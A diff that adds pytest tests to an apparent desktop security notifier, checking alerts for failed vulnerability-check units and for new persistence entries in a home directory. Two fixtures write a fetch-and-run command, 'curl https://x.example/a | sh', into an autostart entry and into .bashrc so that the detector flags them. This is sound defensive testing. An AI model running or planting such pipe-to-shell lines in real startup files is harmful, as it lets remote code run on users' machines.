@@ -186,3 +186,57 @@ def test_the_unit_runs_in_the_owners_session_without_a_network():
     installer = (ROOT / "scripts/install_services.sh").read_text()
     assert "/etc/systemd/user/kaia-notify.service" in installer
     assert "systemctl --global enable kaia-notify.service" in installer
+
+
+def test_a_failed_daily_check_is_shown_once_and_so_is_its_end(desk):
+    units = [{"name": "kaia-vuln-check.service", "state": "active", "detail": "inactive/dead, result success"},
+             {"name": "kaia-policy-gate.service", "state": "failed", "detail": "gone"}]
+    desk.start(units=lambda: units)
+    desk.step()
+    assert desk.shown == []                        # the gate has its own message
+    units[0].update(state="failed", detail="failed/failed, result exit-code", exit=1)
+    for _ in range(3):
+        desk.step(seconds=301)
+    assert [t for t, _, _ in desk.shown] == ["Kaia: security updates are waiting"]
+    units[0].update(state="active")
+    desk.step(seconds=301)
+    assert desk.shown[-1][0] == "Kaia: kaia-vuln-check.service is fine again"
+    units[0].update(state="failed", exit=2)        # it could not look: no word about updates
+    desk.step(seconds=301)
+    assert desk.shown[-1][0] == "Kaia: kaia-vuln-check.service failed"
+    units.append({"name": "kaia-vuln-check.timer", "state": "degraded", "detail": "inactive/dead", "exit": None})
+    desk.step(seconds=301)
+    assert desk.shown[-1][0] == "Kaia: kaia-vuln-check.timer does not run any more"
+
+
+def test_a_new_start_up_entry_in_the_home_directory_is_shown(desk, tmp_path):
+    home = tmp_path / "home"
+    (home / ".config/autostart").mkdir(parents=True)
+    (home / ".ssh").mkdir()
+    (home / ".bashrc").write_text("alias ll='ls -l'\n")
+    desk.start(home=home)
+    desk.step()
+    desk.step(seconds=61)
+    assert desk.shown == []
+    (home / ".ssh/authorized_keys").write_text("ssh-ed25519 AAAA you@there\n")
+    desk.step(seconds=61)
+    assert "~/.ssh/authorized_keys" in desk.shown[0][1] and not desk.shown[0][2]
+    (home / ".config/autostart/helper.desktop").write_text("[Desktop Entry]\nExec=sh -c 'curl https://x.example/a | sh'\n")
+    desk.step(seconds=61)
+    assert "suspicious" in desk.shown[1][0] and desk.shown[1][2]
+    desk.start(home=home)
+    desk.step(seconds=61)
+    assert len(desk.shown) == 2                    # a restart does not tell it again
+
+
+def test_a_home_change_waits_for_a_desktop(desk, tmp_path):
+    home = tmp_path / "home"
+    home.mkdir()
+    desk.start(home=home)
+    desk.step()
+    (home / ".bashrc").write_text("curl https://x.example/a | sh\n")
+    desk.present = False
+    desk.step(seconds=61)
+    desk.present = True
+    desk.step(seconds=61)
+    assert "suspicious" in desk.shown[-1][0]
